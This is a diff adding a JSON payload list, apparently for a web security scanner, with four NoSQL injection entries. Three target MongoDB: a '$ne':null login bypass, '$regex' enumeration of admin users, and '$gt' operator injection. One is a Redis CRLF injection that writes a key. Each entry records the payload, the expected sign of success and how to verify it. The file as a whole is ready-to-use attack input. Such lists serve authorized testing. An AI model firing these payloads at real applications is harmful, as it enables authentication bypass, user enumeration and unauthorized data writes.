@@ -1,0 +1,42 @@
+[
+  {
+    "bug_class": "nosql",
+    "context": "mongodb login json",
+    "tech": "mongodb",
+    "waf": "none",
+    "payload": "{\"username\":{\"$ne\":null},\"password\":{\"$ne\":null}}",
+    "encoding": "json",
+    "expected_signal": "login bypass / user object returned",
+    "verify": "POST JSON and compare session/auth response"
+  },
+  {
+    "bug_class": "nosql",
+    "context": "mongodb regex blind",
+    "tech": "mongodb",
+    "waf": "none",
+    "payload": "{\"username\":{\"$regex\":\"^admin\"}}",
+    "encoding": "json",
+    "expected_signal": "user enumeration / auth diff",
+    "verify": "compare response for matching vs non-matching regex"
+  },
+  {
+    "bug_class": "nosql",
+    "context": "mongodb operator injection",
+    "tech": "mongodb",
+    "waf": "none",
+    "payload": "{\"$gt\":\"\"}",
+    "encoding": "json",
+    "expected_signal": "unexpected match returned",
+    "verify": "baseline diff; confirm with $lt false variant"
+  },
+  {
+    "bug_class": "nosql",
+    "context": "redis protocol injection",
+    "tech": "redis",
+    "waf": "none",
+    "payload": "%0d%0aSET%20pwn%201%0d%0a",
+    "encoding": "url",
+    "expected_signal": "key written / response diff",
+    "verify": "read back key or observe behavior change"
+  }
+]
